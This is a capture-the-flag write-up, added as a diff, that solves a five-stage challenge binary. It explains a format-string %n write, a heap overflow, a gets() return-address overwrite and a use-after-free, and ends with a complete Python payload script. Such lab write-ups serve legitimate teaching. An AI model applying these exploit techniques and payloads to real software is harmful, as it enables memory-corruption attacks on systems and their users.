@@ -1,0 +1,204 @@
+Program consist of stages so let's look at them seperately.
+
+# First Stage
+The first stage wants us to modify memory at `0x70707070`. If we look
+at decompilation in Ghidra:
+```
+    fgets((char *)&local_118,0x100,stdin);
+    printf((char *)&local_118);
+```
+Our output is directly used in printf which we can use to write to that memory.
+Needed address is stored in stack so if we force printf to eat the stack enough
+we can get to 0x70707070. We can do that using the format `%p`. Give the program
+bunch of those and when it spills 0x70707070 stop and change that %p to %n which
+will write to that address. 
+
+
+
+
+
+# Second stage
+The second stage is easy to figure out. In the decompilation we can see that
+the needed number is between 0x1001 and 0xfff which is 0x1000 that is 4096 
+in decimal.
+
+Decompilation:
+```
+  while( true ) {
+    while( true ) {
+      printf(
+            "You walk over to the machine and it prompts you with a simple message: How many volts s hould be sent to the machine: "
+            );
+      local_c = 0;
+      local_10 = 0;
+      __isoc99_scanf(&DAT_004027f6,&local_10);
+      do {
+        iVar1 = getchar();
+      } while (iVar1 != 10);
+      if ((int)local_10 < 0x1001) break; // here
+      puts("That much power is not allowed!");
+      puts("try again!");
+    }
+    local_c = local_10;
+    if (0xfff < local_10) break; // here
+    puts("Not enough power...");
+    puts("try again!");
+  }
+```
+
+
+
+
+
+# Third stage
+The third stage wants us to modify a string. If we look at the decompilation:
+```
+  uVar3 = FUN_004011c0("CUSTOM TEXT HERE");
+  __s1 = (char *)FUN_004011c0("0xL0CCED");
+  do {
+    ....
+    iVar2 = getchar();
+    cVar1 = (char)iVar2;
+    if (cVar1 == '3') {
+      __isoc99_scanf(&DAT_004021e4,uVar3);
+    }
+    ...
+    iVar2 = strcmp(__s1,"0P3N");
+  } while (iVar2 != 0);
+```
+(FUN_004011c0 is just strdup)
+It wants us to modify `__s1` but scanf takes `uVar3`. We will use the fact that
+they are allocated right after another so they will be near to each other. Just
+put in some random characters until you see the effects in the `0xL0CCED` string.
+And set it to 0P3N because that is the condition to exit the do-while loop.
+
+
+
+
+
+# Fourth stage
+The fourth stage wants us to change the return address. In the decompilation:
+``` 
+  char local_12 [10];
+  
+  printf(
+        "This room is pitch black besides a screen and you dont know what to do... you say something  out loud and it shows up on the screen!"
+        );
+  gets(local_12);
+```
+we can see that it uses `gets`, which we can use to change the return address.
+Either use a debugger or guess your way to the address. I used gdb to look at
+stack:
+```
+0x7fffffffe3c0:	0xffffe400	0x41417fff	0x41414141	0x41414141
+0x7fffffffe3d0:	0xffffe400	0x00007fff	0x0040169e	0x00000000
+0x7fffffffe3e0:	0x00000021	0x00000000	0x00000000	0x33000000
+```
+I entered A(0x41)'s to just fill out the buffer. The return address is `0x0040169e`.
+So we need to put 8 bytes after filling out the buffer which is 10 bytes so our
+input will be 18 bytes + address. You have freedom about where you want to return
+because there are multiple successful routes. I selected the address `0x00401526`
+which goes to
+```
+    puts("The room lights up and you see an open door... You walk thru it!");
+    ending();
+    return;
+```
+You can also go to `0x00401473` which skips the last stage.
+
+# Ending
+The ending stage is just have some bad logic.
+
+In the decompilation:
+```
+  do {
+    while( true ) {
+      printf("1. Say word one\n2. Say word two\n3. Reset\n4. Attempt");
+      iVar2 = getchar();
+      cVar1 = (char)iVar2;
+      if (cVar1 == '4') break;
+      if (cVar1 < '5') {
+        if (cVar1 == '3') {
+          if (local_10 != (char *)0x0) {
+            free(local_10);
+          }
+          if (local_18 != (char *)0x0) {
+            free(local_18);
+          }
+        }
+        else if (cVar1 < '4') {
+          if (cVar1 == '1') {
+            local_10 = (char *)malloc(10);
+            __isoc99_scanf(&DAT_004021e4,local_10);
+            iVar2 = strcmp(local_10,"Youre");
+            if (iVar2 == 0) {
+              puts("\x1b[31mSorry what was that? =)\x1b[0m");
+              free(local_10);
+              local_10 = (char *)0x0;
+            }
+          }
+          else if (cVar1 == '2') {
+            local_18 = (char *)malloc(10);
+            __isoc99_scanf(&DAT_004021e4,local_18);
+          }
+        }
+      }
+    }
+    iVar2 = strcmp(local_10,"Youre");
+  } while ((iVar2 != 0) || (iVar2 = strcmp(local_18,"Me"), iVar2 != 0));
+```
+we can see that first word must be 'Youre' and second word must be 'Me'. We can't
+directly set 'Youre' because it checks for it. But if we look at the reset function
+it just frees the memory but does not set the variables to 0. We can use this to
+make first word 'Youre' without touching it. This is how we can do it:
+
+1. set the first word so it allocates some memory.
+2. reset it (free first word)
+3. set the second word to 'Youre' (this also sets the first word to 'Youre'
+because reset does not set first word to 0, so the first word still points to same
+memory and when the second word uses malloc it takes the same memory that the first word
+points to.)
+4. set the second word to 'Me'
+5. attempt
+
+
+
+# Payload code in python:
+```
+import sys
+
+# First stage
+payload = b'%p%p%p%p%p%p%p%p%p%p%p%p%p%p%p%p%p%p%p%p%p%p%p%p%p%p%p%p%p%p%p%p%p%p%p%p%p%n'
+payload += b'\n'
+
+# Second stage
+payload += b'4096'
+payload += b'\n'
+
+# Third stage
+payload += b'3'
+payload += b'\n'
+payload += b'AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA0P3N'
+payload += b'\n'
+
+# Fourth stage
+payload += b'AAAAAAAAAABBBBCCCC'
+payload += b"\x26\x15\x40\x00"
+payload += b'\n'
+
+# Ending
+payload += b'1\nx'
+payload += b'\n'
+payload += b'3'
+payload += b'\n'
+payload += b'2\nYoure'
+payload += b'\n'
+payload += b'2\nMe'
+payload += b'\n'
+payload += b'4'
+payload += b'\n'
+
+sys.stdout.buffer.write(payload)
+```
+
+
